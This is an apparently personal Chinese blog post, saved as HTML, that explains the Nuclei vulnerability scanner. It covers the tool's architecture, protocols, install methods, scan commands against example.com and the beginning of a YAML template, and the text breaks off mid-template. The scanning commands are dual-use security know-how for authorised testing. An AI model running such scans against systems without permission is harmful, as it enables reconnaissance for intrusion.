@@ -1,0 +1,1041 @@
+
+<!DOCTYPE html><html lang="zh-CN">
+
+<head>
+  <meta charset="utf-8">
+  <meta name="hexo-theme" content="https://github.com/xaoxuu/hexo-theme-stellar/tree/1.28.1" theme-name="Stellar" theme-version="1.28.1">
+  
+  <meta name="generator" content="Hexo 6.3.0">
+  <meta http-equiv='x-dns-prefetch-control' content='on' />
+  
+  <meta name="renderer" content="webkit">
+  <meta name="force-rendering" content="webkit">
+  <meta http-equiv="X-UA-Compatible" content="IE=Edge,chrome=1">
+  <meta name="HandheldFriendly" content="True">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+  <meta name="theme-color" media="(prefers-color-scheme: light)" content="#f9fafb">
+  <meta name="theme-color" media="(prefers-color-scheme: dark)" content="#000">
+  <title>GitHub热门项目-Nuclei漏洞扫描引擎深度解析 - MiKey</title>
+  
+    <meta name="description" content="Nuclei是ProjectDiscovery开发的快速、可定制的漏洞扫描器，基于YAML模板实现漏洞检测。凭借其高性能和灵活的模板系统，已成为安全研究人员和渗透测试人员的必备工具，GitHub Star数超过20k。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="GitHub热门项目-Nuclei漏洞扫描引擎深度解析">
+<meta property="og:url" content="http://mikeytki.github.io/posts/53b9c00d/index.html">
+<meta property="og:site_name" content="MiKey">
+<meta property="og:description" content="Nuclei是ProjectDiscovery开发的快速、可定制的漏洞扫描器，基于YAML模板实现漏洞检测。凭借其高性能和灵活的模板系统，已成为安全研究人员和渗透测试人员的必备工具，GitHub Star数超过20k。">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2025-06-25T05:00:00.000Z">
+<meta property="article:modified_time" content="2025-12-27T17:06:19.773Z">
+<meta property="article:author" content="Mikey">
+<meta property="article:tag" content="网络安全">
+<meta property="article:tag" content="渗透测试">
+<meta property="article:tag" content="GitHub项目">
+<meta property="article:tag" content="漏洞扫描">
+<meta property="article:tag" content="自动化安全">
+<meta name="twitter:card" content="summary">
+  
+  
+  <meta name="keywords" content="网络安全,渗透测试,GitHub项目,漏洞扫描,自动化安全">
+  <!-- feed -->
+  
+    <link rel="alternate" href="/atom.xml" title="MiKey" type="application/atom+xml">
+  
+  <link rel="stylesheet" href="/css/main.css?v=1.28.1">
+  
+    <link rel="shortcut icon" href="https://cdn.jsdmirror.com/gh/mikeytki/CDN/img/M.png">
+  
+  
+  
+
+  <!-- Include Font Awesome -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css" media="defer" onload="this.media='all'">
+   
+<!-- hexo injector head_end start --><link rel="stylesheet" href="https://cdn.jsdelivr.net/gh/Zfour/Butterfly-double-row-display@1.00/cardlistpost.min.css"/>
+<style>#recent-posts > .recent-post-item >.recent-post-info > .article-meta-wrap > .tags:before {content:"\A";
+  white-space: pre;}#recent-posts > .recent-post-item >.recent-post-info > .article-meta-wrap > .tags > .article-meta__separator{display:none}</style>
+<!-- hexo injector head_end end --></head><body><div class="sitebg"><div class="siteblur"></div></div>
+
+<div class="l_body s:aa content tech" id="start" layout="post" ><aside class="l_left"><div class="leftbar-container">
+
+
+<header class="header"><div class="logo-wrap"><a class="avatar" href="/"><div class="bg" style="opacity:0;background-image:url(https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/avatar/round/rainbow64@3x.webp);"></div><img no-lazy class="avatar" src="https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/7.png" onerror="javascript:this.classList.add('error');this.src='https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/image/2659360.svg';"></a><a class="title" href="/"><div class="main" ff="title">MiKey</div><div class="sub normal cap">TK</div><div class="sub hover cap" style="opacity:0"> MiKey</div></a></div></header>
+
+<div class="nav-area">
+<div class="search-wrapper" id="search-wrapper"><form class="search-form"><a class="search-button" onclick="document.getElementById(&quot;search-input&quot;).focus();"><svg t="1705074644177" viewBox="0 0 1025 1024" version="1.1" xmlns="http://www.w3.org/2000/svg" p-id="1560" width="200" height="200"><path d="M1008.839137 935.96571L792.364903 719.491476a56.783488 56.783488 0 0 0-80.152866 0 358.53545 358.53545 0 1 1 100.857314-335.166073 362.840335 362.840335 0 0 1-3.689902 170.145468 51.248635 51.248635 0 1 0 99.217358 26.444296 462.057693 462.057693 0 1 0-158.255785 242.303546l185.930047 185.725053a51.248635 51.248635 0 0 0 72.568068 0 51.248635 51.248635 0 0 0 0-72.978056z" p-id="1561"></path><path d="M616.479587 615.969233a50.428657 50.428657 0 0 0-61.498362-5.534852 174.655348 174.655348 0 0 1-177.525271 3.484907 49.403684 49.403684 0 0 0-58.833433 6.76482l-3.074918 2.869923a49.403684 49.403684 0 0 0 8.609771 78.10292 277.767601 277.767601 0 0 0 286.992355-5.739847 49.403684 49.403684 0 0 0 8.404776-76.667958z" p-id="1562"></path></svg></a><input type="text" class="search-input" id="search-input" placeholder="站内搜索"></form><div id="search-result"></div><div class="search-no-result">没有找到内容！</div></div>
+
+
+<nav class="menu dis-select"><a class="nav-item active" title="博客" href="/" style="color:#1BCDFC"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" fill-rule="evenodd" d="M5.879 2.879C5 3.757 5 5.172 5 8v8c0 2.828 0 4.243.879 5.121C6.757 22 8.172 22 11 22h2c2.828 0 4.243 0 5.121-.879C19 20.243 19 18.828 19 16V8c0-2.828 0-4.243-.879-5.121C17.243 2 15.828 2 13 2h-2c-2.828 0-4.243 0-5.121.879M8.25 17a.75.75 0 0 1 .75-.75h3a.75.75 0 0 1 0 1.5H9a.75.75 0 0 1-.75-.75M9 12.25a.75.75 0 0 0 0 1.5h6a.75.75 0 0 0 0-1.5zM8.25 9A.75.75 0 0 1 9 8.25h6a.75.75 0 0 1 0 1.5H9A.75.75 0 0 1 8.25 9" clip-rule="evenodd"/><path fill="currentColor" d="M5.235 4.058C5 4.941 5 6.177 5 8v8c0 1.823 0 3.058.235 3.942L5 19.924c-.975-.096-1.631-.313-2.121-.803C2 18.243 2 16.828 2 14v-4c0-2.829 0-4.243.879-5.121c.49-.49 1.146-.707 2.121-.803zm13.53 15.884C19 19.058 19 17.822 19 16V8c0-1.823 0-3.059-.235-3.942l.235.018c.975.096 1.631.313 2.121.803C22 5.757 22 7.17 22 9.999v4c0 2.83 0 4.243-.879 5.122c-.49.49-1.146.707-2.121.803z" opacity=".5"/></svg></a><a class="nav-item" title="文档" href="/wiki/" style="color:#3DC550"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" fill-rule="evenodd" d="M14.25 4.48v3.057c0 .111 0 .27.02.406a.936.936 0 0 0 .445.683a.96.96 0 0 0 .783.072c.13-.04.272-.108.378-.159L17 8.005l1.124.534c.106.05.248.119.378.16a.958.958 0 0 0 .783-.073a.936.936 0 0 0 .444-.683c.021-.136.021-.295.021-.406V3.031c.113-.005.224-.01.332-.013C21.154 2.98 22 3.86 22 4.933v11.21c0 1.112-.906 2.01-2.015 2.08c-.97.06-2.108.179-2.985.41c-1.082.286-1.99 1.068-3.373 1.436c-.626.167-1.324.257-1.627.323V5.174c.32-.079 1.382-.203 1.674-.371c.184-.107.377-.216.576-.323m5.478 8.338a.75.75 0 0 1-.546.91l-4 1a.75.75 0 0 1-.364-1.456l4-1a.75.75 0 0 1 .91.546" clip-rule="evenodd"/><path fill="currentColor" d="M18.25 3.151c-.62.073-1.23.18-1.75.336a8.2 8.2 0 0 0-.75.27v3.182l.75-.356l.008-.005a1.13 1.13 0 0 1 .492-.13c.047 0 .094.004.138.01c.175.029.315.1.354.12l.009.005l.749.356V3.647z"/><path fill="currentColor" d="M12 5.214c-.334-.064-1.057-.161-1.718-.339C8.938 4.515 8.05 3.765 7 3.487c-.887-.234-2.041-.352-3.018-.412C2.886 3.007 2 3.9 2 4.998v11.146c0 1.11.906 2.01 2.015 2.079c.97.06 2.108.179 2.985.41c.486.129 1.216.431 1.873.726c1.005.451 2.052.797 3.127 1.034z" opacity=".5"/><path fill="currentColor" d="M4.273 12.818a.75.75 0 0 1 .91-.545l4 1a.75.75 0 1 1-.365 1.455l-4-1a.75.75 0 0 1-.545-.91m.909-4.545a.75.75 0 1 0-.364 1.455l4 1a.75.75 0 0 0 .364-1.455z"/></svg></a><a class="nav-item" title="探索" href="/explore/" style="color:#FA6400"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M20 12a8 8 0 1 1-16 0a8 8 0 0 1 16 0" opacity=".5"/><path fill="currentColor" d="M17.712 5.453c1.047-.193 2.006-.259 2.797-.152c.77.103 1.536.393 1.956 1.064c.446.714.312 1.542-.012 2.258c-.33.728-.918 1.499-1.672 2.268c-1.516 1.547-3.836 3.226-6.597 4.697c-2.763 1.472-5.495 2.484-7.694 2.92c-1.095.217-2.098.299-2.923.201c-.8-.095-1.6-.383-2.032-1.075c-.47-.752-.296-1.63.07-2.379c.375-.768 1.032-1.586 1.872-2.403L4 12.416c0 .219.083.71.168 1.146c.045.23.09.444.123.596c-.652.666-1.098 1.263-1.339 1.756c-.277.567-.208.825-.145.925c.072.116.305.305.937.38c.609.073 1.44.018 2.455-.183c2.02-.4 4.613-1.351 7.28-2.772c2.667-1.42 4.85-3.015 6.23-4.423c.694-.707 1.15-1.334 1.377-1.836c.233-.515.167-.75.107-.844c-.07-.112-.289-.294-.883-.374c-.542-.072-1.272-.041-2.163.112L16.87 5.656c.338-.101.658-.17.842-.203"/></svg></a><a class="nav-item" title="社交" href="/friends/" style="color:#F44336"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="m13.629 20.472l-.542.916c-.483.816-1.69.816-2.174 0l-.542-.916c-.42-.71-.63-1.066-.968-1.262c-.338-.197-.763-.204-1.613-.219c-1.256-.021-2.043-.098-2.703-.372a5 5 0 0 1-2.706-2.706C2 14.995 2 13.83 2 11.5v-1c0-3.273 0-4.91.737-6.112a5 5 0 0 1 1.65-1.651C5.59 2 7.228 2 10.5 2h3c3.273 0 4.91 0 6.113.737a5 5 0 0 1 1.65 1.65C22 5.59 22 7.228 22 10.5v1c0 2.33 0 3.495-.38 4.413a5 5 0 0 1-2.707 2.706c-.66.274-1.447.35-2.703.372c-.85.015-1.275.022-1.613.219c-.338.196-.548.551-.968 1.262" opacity=".5"/><path fill="currentColor" d="M10.99 14.308c-1.327-.978-3.49-2.84-3.49-4.593c0-2.677 2.475-3.677 4.5-1.609c2.025-2.068 4.5-1.068 4.5 1.609c0 1.752-2.163 3.615-3.49 4.593c-.454.335-.681.502-1.01.502c-.329 0-.556-.167-1.01-.502"/></svg></a><a class="nav-item" title="利润计算器" href="/calculator/" style="color:#34eb5e"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="2" width="16" height="20" rx="3"/><path d="M8 7h8M8 12h2m4 0h2M8 16h2m4 0h2M8 20h8"/></svg></a><a class="nav-item" title="undefined" target="_blank" rel="noopener" href="https://github.com/mikeytki/mikeytki.github.io"><img src="https://cdn.jsdmirror.com/gh/mikeytki/CDN@main/img/github.svg"/></a><a class="nav-item" title="摄影" href="/Gallery/"><img src="https://cdn.jsdmirror.com/gh/cdn-x/placeholder@1.0.12/social/3616429.svg"/></a><a class="nav-item" title="关于" href="/about/#comments"><img src="https://cdn.jsdmirror.com/gh/cdn-x/placeholder@1.0.12/social/942ebbf1a4b91.svg"/></a></nav>
+</div>
+<div class="widgets">
+<widget class="widget-wrapper markdown"><div class="widget-body fs14"><p>欢迎来到小破站哟~<br><span id="jinrishici-sentence">正在加载今日诗词….</span></p>
+<script src="https://sdk.jinrishici.com/v2/browser/jinrishici.js" charset="utf-8"></script>
+
+<div class="linklist center" style="grid-template-columns:repeat(1,1fr);">
+<a class="link" title="前往专栏" href="/archives/"><div class="flex"><img  src="https://aran-bucket1.oss-cn-beijing.aliyuncs.com/img_forMarkdown/专栏.svg" /><span>前往专栏</span></div></a></div></div></widget>
+
+
+
+<widget class="widget-wrapper post-list"><div class="widget-header dis-select"><span class="name">最近更新</span></div><div class="widget-body fs14"><a class="item title" href="/posts/61142562/"><span class="title">渗透基础篇</span></a><a class="item title" href="/posts/b1ad0e26/"><span class="title">Linux Shell 常用命令速查</span></a><a class="item title" href="/posts/a0ff80f/"><span class="title">企业级SD-WAN网络架构设计与部署</span></a><a class="item title" href="/posts/a688c2be/"><span class="title">MPLS VPN企业组网实战</span></a><a class="item title" href="/posts/a02eb088/"><span class="title">hexo-stellar全局音乐</span></a><a class="item title" href="/posts/53b9c00d/"><span class="title">GitHub热门项目-Nuclei漏洞扫描引擎深度解析</span></a><a class="item title" href="/posts/23143de8/"><span class="title">GitHub热门项目-Hashcat密码破解原理与实战</span></a><a class="item title" href="/posts/feca31b0/"><span class="title">GitHub热门项目-Frp内网穿透原理与高级用法</span></a><a class="item title" href="/posts/4f9d7947/"><span class="title">GitHub热门项目-Cobalt Strike红队攻防深度解析</span></a><a class="item title" href="/posts/c5b8a5c1/"><span class="title">GitHub热门项目-BloodHound域渗透分析工具深度解析</span></a></div></widget>
+</div>
+
+</div></aside><div class="l_main" id="main">
+
+
+
+
+
+<div class="article banner top"><img class="bg" src="https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/58.jpg">
+  <div class="content">
+    <div class="top bread-nav footnote"><div class="left"><div class="flex-row" id="breadcrumb"><a class="cap breadcrumb" href="/">主页</a>
+<span class="sep"></span><a class="cap breadcrumb" href="/">文章</a><span class="sep"></span><a class="cap breadcrumb-link" href="/categories/web/">web</a></div><div id="tag"> <span>&nbsp标签：</span><a class="cap breadcrumb-link" href="/tags/GitHub%E9%A1%B9%E7%9B%AE/">GitHub项目</a>&nbsp; <a class="cap breadcrumb-link" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a>&nbsp; <a class="cap breadcrumb-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/">漏洞扫描</a>&nbsp; <a class="cap breadcrumb-link" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a>&nbsp; <a class="cap breadcrumb-link" href="/tags/%E8%87%AA%E5%8A%A8%E5%8C%96%E5%AE%89%E5%85%A8/">自动化安全</a>&nbsp</div>
+<div class="flex-row" id="post-meta"><span class="text created">发布于：<time datetime="2025-06-25T05:00:00.000Z">2025-06-25</time></span><span class="sep updated"></span><span class="text updated">更新于：<time datetime="2025-12-27T17:06:19.773Z">2025-12-28</time></span></div></div></div>
+    
+    <div class="bottom only-title">
+      
+      <div class="text-area">
+        <h1 class="text title"><span>GitHub热门项目-Nuclei漏洞扫描引擎深度解析</span></h1>
+        
+      </div>
+    </div>
+    
+  </div>
+  </div><article class="md-text content"><p>Nuclei是ProjectDiscovery开发的快速、可定制的漏洞扫描器，基于YAML模板实现漏洞检测。凭借其高性能和灵活的模板系统，已成为安全研究人员和渗透测试人员的必备工具，GitHub Star数超过20k。</p>
+<span id="more"></span>
+
+<blockquote>
+<p><strong>使用背景</strong>：公司内部攻防演练和周会巡检都用Nuclei，所以文章里会加入一些“踩坑”记录（例如模板过载、OOB忘记关导致告警被打爆）。</p>
+</blockquote>
+<h2><span id="一-nuclei概述">一、Nuclei概述</span></h2><h3><span id="11-项目信息">1.1 项目信息</span></h3><table>
+<thead>
+<tr>
+<th>属性</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>项目地址</td>
+<td><a target="_blank" rel="noopener" href="https://github.com/projectdiscovery/nuclei">https://github.com/projectdiscovery/nuclei</a></td>
+</tr>
+<tr>
+<td>开发语言</td>
+<td>Go</td>
+</tr>
+<tr>
+<td>GitHub Stars</td>
+<td>20k+</td>
+</tr>
+<tr>
+<td>开源协议</td>
+<td>MIT</td>
+</tr>
+<tr>
+<td>最新版本</td>
+<td>v3.x</td>
+</tr>
+<tr>
+<td>模板仓库</td>
+<td>nuclei-templates (9k+ templates)</td>
+</tr>
+</tbody></table>
+<h3><span id="12-核心特性">1.2 核心特性</span></h3><figure class="highlight mipsasm"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">┌─────────────────────────────────────────────────────────────┐</span><br><span class="line">│                    Nuclei 核心架构                           │</span><br><span class="line">├─────────────────────────────────────────────────────────────┤</span><br><span class="line">│  ┌─────────────┐  ┌─────────────┐  ┌─────────────┐         │</span><br><span class="line">│  │   模板引擎   │  │   协议支持   │  │   输出模块   │         │</span><br><span class="line">│  │   (YAML)    │  │  (多协议)   │  │  (多格式)   │         │</span><br><span class="line">│  └─────────────┘  └─────────────┘  └─────────────┘         │</span><br><span class="line">│         │                │                │                 │</span><br><span class="line">│  ┌──────▼──────────────────▼────────────────▼──────┐       │</span><br><span class="line">│  │              扫描引擎 (<span class="keyword">Scan </span>Engine)              │       │</span><br><span class="line">│  │  ┌────────┐ ┌────────┐ ┌────────┐ ┌────────┐   │       │</span><br><span class="line">│  │  │ HTTP   │ │  DNS   │ │  TCP   │ │  更多   │   │       │</span><br><span class="line">│  │  │ <span class="keyword">Scanner│ </span>│ <span class="keyword">Scanner│ </span>│ <span class="keyword">Scanner│ </span>│ ...    │   │       │</span><br><span class="line">│  │  └────────┘ └────────┘ └────────┘ └────────┘   │       │</span><br><span class="line">│  └─────────────────────────────────────────────────┘       │</span><br><span class="line">│                          │                                  │</span><br><span class="line">│  ┌───────────────────────▼───────────────────────┐         │</span><br><span class="line">│  │           并发控制 &amp; 速率限制                    │         │</span><br><span class="line">│  └───────────────────────────────────────────────┘         │</span><br><span class="line">└─────────────────────────────────────────────────────────────┘</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>模板引擎</strong>：负责解析YAML模板与DSL逻辑，等同于“规则库”。</li>
+<li><strong>协议扫描器</strong>：HTTP&#x2F;DNS&#x2F;TCP等模块独立运行，常见问题大多是这里的参数没写对。</li>
+<li><strong>并发控制&#x2F;速率限制</strong>：是压测和生产任务之间的“刹车系统”，忽略它就很容易把目标扫挂。</li>
+</ul>
+<h3><span id="13-支持的协议">1.3 支持的协议</span></h3><table>
+<thead>
+<tr>
+<th>协议</th>
+<th>用途</th>
+<th>示例场景</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>HTTP</td>
+<td>Web漏洞扫描</td>
+<td>XSS、SQL注入、RCE</td>
+</tr>
+<tr>
+<td>DNS</td>
+<td>DNS记录检测</td>
+<td>子域名接管、DNS配置</td>
+</tr>
+<tr>
+<td>TCP</td>
+<td>端口服务检测</td>
+<td>服务指纹、Banner抓取</td>
+</tr>
+<tr>
+<td>SSL</td>
+<td>证书检测</td>
+<td>证书过期、弱加密</td>
+</tr>
+<tr>
+<td>File</td>
+<td>本地文件分析</td>
+<td>配置审计、敏感信息</td>
+</tr>
+<tr>
+<td>Headless</td>
+<td>浏览器渲染</td>
+<td>DOM XSS、JS分析</td>
+</tr>
+<tr>
+<td>Websocket</td>
+<td>WS协议检测</td>
+<td>WS漏洞检测</td>
+</tr>
+<tr>
+<td>WHOIS</td>
+<td>域名信息</td>
+<td>域名到期检测</td>
+</tr>
+<tr>
+<td>Code</td>
+<td>代码执行</td>
+<td>自定义检测逻辑</td>
+</tr>
+</tbody></table>
+<h2><span id="二-安装与基础使用">二、安装与基础使用</span></h2><h3><span id="21-安装方式">2.1 安装方式</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>多种安装方式</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 方式1：Go安装（推荐）</span></span><br><span class="line">go install -v github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方式2：二进制下载</span></span><br><span class="line"><span class="comment"># 从 https://github.com/projectdiscovery/nuclei/releases 下载</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方式3：Docker</span></span><br><span class="line">docker pull projectdiscovery/nuclei:latest</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方式4：Homebrew (macOS)</span></span><br><span class="line">brew install nuclei</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方式5：源码编译</span></span><br><span class="line">git <span class="built_in">clone</span> https://github.com/projectdiscovery/nuclei.git</span><br><span class="line"><span class="built_in">cd</span> nuclei/cmd/nuclei</span><br><span class="line">go build .</span><br><span class="line"></span><br><span class="line"><span class="comment"># 更新模板库</span></span><br><span class="line">nuclei -update-templates</span><br></pre></td></tr></table></figure></div></details>
+
+<blockquote>
+<p><strong>环境提醒</strong>：Go安装方式要保证<code>GOBIN</code>在<code>$PATH</code>里，Mac上经常因为权限缺失导致<code>nuclei</code>无法直接运行；Docker版本虽然省心，但大批量扫描会额外吃掉磁盘IO，要提前监控。</p>
+</blockquote>
+<h3><span id="22-基础扫描命令">2.2 基础扫描命令</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>常用扫描命令</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 基础扫描</span></span><br><span class="line">nuclei -u https://example.com</span><br><span class="line"></span><br><span class="line"><span class="comment"># 扫描URL列表</span></span><br><span class="line">nuclei -l urls.txt</span><br><span class="line"></span><br><span class="line"><span class="comment"># 指定模板扫描</span></span><br><span class="line">nuclei -u https://example.com -t cves/</span><br><span class="line">nuclei -u https://example.com -t exposures/configs/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 按严重程度过滤</span></span><br><span class="line">nuclei -u https://example.com -s critical,high</span><br><span class="line"></span><br><span class="line"><span class="comment"># 按标签过滤</span></span><br><span class="line">nuclei -u https://example.com -tags cve,rce,lfi</span><br><span class="line"></span><br><span class="line"><span class="comment"># 排除特定模板</span></span><br><span class="line">nuclei -u https://example.com -exclude-templates dos/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 并发控制</span></span><br><span class="line">nuclei -u https://example.com -c 50 -rl 150</span><br><span class="line"></span><br><span class="line"><span class="comment"># 输出结果</span></span><br><span class="line">nuclei -u https://example.com -o results.txt</span><br><span class="line">nuclei -u https://example.com -json -o results.json</span><br><span class="line"></span><br><span class="line"><span class="comment"># 静默模式（仅输出发现）</span></span><br><span class="line">nuclei -u https://example.com -silent</span><br><span class="line"></span><br><span class="line"><span class="comment"># 详细模式</span></span><br><span class="line">nuclei -u https://example.com -v</span><br><span class="line">nuclei -u https://example.com -debug</span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="23-高级扫描选项">2.3 高级扫描选项</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>高级选项</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 代理设置</span></span><br><span class="line">nuclei -u https://example.com -proxy http://127.0.0.1:8080</span><br><span class="line"></span><br><span class="line"><span class="comment"># 自定义Header</span></span><br><span class="line">nuclei -u https://example.com -H <span class="string">&quot;Authorization: Bearer token123&quot;</span></span><br><span class="line">nuclei -u https://example.com -H <span class="string">&quot;Cookie: session=abc123&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 认证扫描</span></span><br><span class="line">nuclei -u https://example.com -auth-file auth.yaml</span><br><span class="line"></span><br><span class="line"><span class="comment"># 速率限制</span></span><br><span class="line">nuclei -u https://example.com -rl 100 -rlm 1000</span><br><span class="line"></span><br><span class="line"><span class="comment"># 超时设置</span></span><br><span class="line">nuclei -u https://example.com -<span class="built_in">timeout</span> 10</span><br><span class="line"></span><br><span class="line"><span class="comment"># 重试次数</span></span><br><span class="line">nuclei -u https://example.com -retries 3</span><br><span class="line"></span><br><span class="line"><span class="comment"># 批量模式</span></span><br><span class="line">nuclei -u https://example.com -bulk-size 50 -c 25</span><br><span class="line"></span><br><span class="line"><span class="comment"># 无头浏览器模式</span></span><br><span class="line">nuclei -u https://example.com -headless</span><br><span class="line"></span><br><span class="line"><span class="comment"># 系统DNS解析</span></span><br><span class="line">nuclei -u https://example.com -system-resolvers</span><br><span class="line"></span><br><span class="line"><span class="comment"># 扫描统计</span></span><br><span class="line">nuclei -u https://example.com -stats -stats-interval 5</span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="24-扫描顺序建议">2.4 扫描顺序建议</span></h3><ol>
+<li><strong>先资产后漏洞</strong>：我通常先跑<code>technologies/</code>、<code>dns/</code>类模板确认指纹，再分阶段加载CVE模板，避免噪声太大。</li>
+<li><strong>先低速再提速</strong>：生产系统初次扫描以<code>-c 20 -rl 50</code>观察目标抗压能力，确认无异常后再递增，别一上来就<code>-c 200</code>。</li>
+<li><strong>落盘策略</strong>：扫描前就决定好<code>-o</code>输出路径和<code>-json</code>格式，方便后续导入SIEM或自建的分析脚本。</li>
+</ol>
+<h2><span id="三-模板系统深度解析">三、模板系统深度解析</span></h2><h3><span id="31-模板结构">3.1 模板结构</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>模板基础结构</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">id:</span> <span class="string">template-id</span>                    <span class="comment"># 唯一标识符</span></span><br><span class="line"></span><br><span class="line"><span class="attr">info:</span>                              <span class="comment"># 模板元信息</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">Template</span> <span class="string">Name</span>              <span class="comment"># 模板名称</span></span><br><span class="line">  <span class="attr">author:</span> <span class="string">author-name</span>              <span class="comment"># 作者</span></span><br><span class="line">  <span class="attr">severity:</span> <span class="string">critical</span>               <span class="comment"># 严重程度: info/low/medium/high/critical</span></span><br><span class="line">  <span class="attr">description:</span> <span class="string">Description</span> <span class="string">here</span>    <span class="comment"># 描述</span></span><br><span class="line">  <span class="attr">reference:</span>                       <span class="comment"># 参考链接</span></span><br><span class="line">    <span class="bullet">-</span> <span class="string">https://example.com/advisory</span></span><br><span class="line">  <span class="attr">tags:</span> <span class="string">cve,rce,wordpress</span>          <span class="comment"># 标签</span></span><br><span class="line">  <span class="attr">classification:</span>                  <span class="comment"># 分类信息</span></span><br><span class="line">    <span class="attr">cvss-metrics:</span> <span class="string">CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</span></span><br><span class="line">    <span class="attr">cvss-score:</span> <span class="number">9.8</span></span><br><span class="line">    <span class="attr">cve-id:</span> <span 